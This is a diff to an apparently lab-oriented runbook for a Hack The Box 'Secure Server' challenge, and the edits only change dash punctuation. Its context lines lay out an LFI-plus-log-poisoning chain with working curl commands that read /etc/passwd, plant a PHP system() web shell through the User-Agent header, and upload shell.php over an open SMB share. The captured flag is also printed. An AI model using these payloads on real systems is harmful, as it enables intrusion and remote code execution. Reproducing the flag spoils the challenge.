@@ -1,4 +1,4 @@
-# Secure Server — Runbook
+# Secure Server :  Runbook
 
 **Challenge:** Secure Server (HTB, Easy, 260 XP)  
 **Author:** ir0nstone  
@@ -22,7 +22,7 @@ Bobby made a "secure server," but someone got in. The goal is to identify every 
 | Path | Purpose |
 |------|---------|
 | `challenge/app/index.php` | Landing page |
-| `challenge/app/our-projects.php` | **Vulnerable page** — LFI via `include "../projects/" . $project` |
+| `challenge/app/our-projects.php` | **Vulnerable page** :  LFI via `include "../projects/" . $project` |
 | `challenge/app/about-us.php` | Static about page |
 | `challenge/app/navbar.php` | Navigation |
 | `challenge/projects/{ares,orion,ceres}` | Project content files served by `our-projects.php` |
@@ -55,7 +55,7 @@ smbclient -p 43822 //154.57.164.82/app -N -c 'ls'
 
 ## 4. Vulnerability analysis
 
-### 4.1 Local File Inclusion — `our-projects.php:7-57`
+### 4.1 Local File Inclusion :  `our-projects.php:7-57`
 
 ```php
 if (isset($_GET["project"])) {
@@ -69,7 +69,7 @@ if (isset($_GET["project"])) {
 - `../projects/` is relative to `/www/app`, so `../../../../etc/passwd` resolves outside the web root.
 - Arbitrary mixed-case filenames also work (extensibility requirement).
 
-### 4.2 Log poisoning — `config/nginx.conf:12`
+### 4.2 Log poisoning :  `config/nginx.conf:12`
 
 ```nginx
 log_format docker '$remote_addr $remote_user $status "$request" "$http_referer" "$http_user_agent" ';
@@ -79,7 +79,7 @@ access_log /var/log/nginx/access.log docker;
 - The `User-Agent` header is written verbatim to `/var/log/nginx/access.log`.
 - Combining (4.1) + (4.2): inject `<?php system(...); ?>` via User-Agent on any request, then LFI-include the access log → server-side PHP executes → **RCE**.
 
-### 4.3 Alternative RCE vector — writable SMB share
+### 4.3 Alternative RCE vector :  writable SMB share
 
 `/www/app` is world-writable via guest SMB (port 43822). Uploading `shell.php` there gives direct `http://<IP>:38295/shell.php?c=<cmd>` RCE without needing log poisoning.
 
@@ -87,15 +87,15 @@ access_log /var/log/nginx/access.log docker;
 
 ## 5. Exploitation (reproduction)
 
-### Step 1 — Confirm LFI
+### Step 1 :  Confirm LFI
 
 ```bash
 curl -s "http://154.57.164.82:38295/our-projects.php?project=../../../../etc/passwd" | grep -c 'root:x'
 ```
 
-Returns `1` — `/etc/passwd` is included.
+Returns `1` :  `/etc/passwd` is included.
 
-### Step 2 — Poison the nginx access log
+### Step 2 :  Poison the nginx access log
 
 ```bash
 UA='<?php system($_GET["c"]); ?>'
@@ -104,16 +104,16 @@ curl -s -m 15 -H "User-Agent: $UA" http://154.57.164.82:38295/ > /dev/null
 
 The UA string is now appended to `/var/log/nginx/access.log` as raw PHP.
 
-### Step 3 — Execute via LFI
+### Step 3 :  Execute via LFI
 
 ```bash
 curl -s -m 20 -H "User-Agent: $UA" \
   "http://154.57.164.82:38295/our-projects.php?project=../../../../var/log/nginx/access.log&c=id"
 ```
 
-Output: `uid=33(www-data) gid=33(www-data) groups=33(www-data)` — RCE confirmed.
+Output: `uid=33(www-data) gid=33(www-data) groups=33(www-data)` :  RCE confirmed.
 
-### Step 4 (alternative) — SMB shell
+### Step 4 (alternative) :  SMB shell
 
 ```bash
 printf '<?php system($_GET["c"]); ?>\n' > /tmp/shell.php
@@ -185,7 +185,7 @@ smbclient -p 43822 //154.57.164.82/app -N -c 'rm shell.php'
 
 ## 9. References
 
-- Provided `exploit.py` (in challenge archive) — documents log-poison + LFI path
-- `secure_server/challenge/app/our-projects.php` — vulnerable source
-- `secure_server/config/nginx.conf` — log format with `$http_user_agent`
+- Provided `exploit.py` (in challenge archive) :  documents log-poison + LFI path
+- `secure_server/challenge/app/our-projects.php` :  vulnerable source
+- `secure_server/config/nginx.conf` :  log format with `$http_user_agent`
 - Flag submitted to HTB: `HTB{p4tcH3d_tH3_fL4wS!!!}`
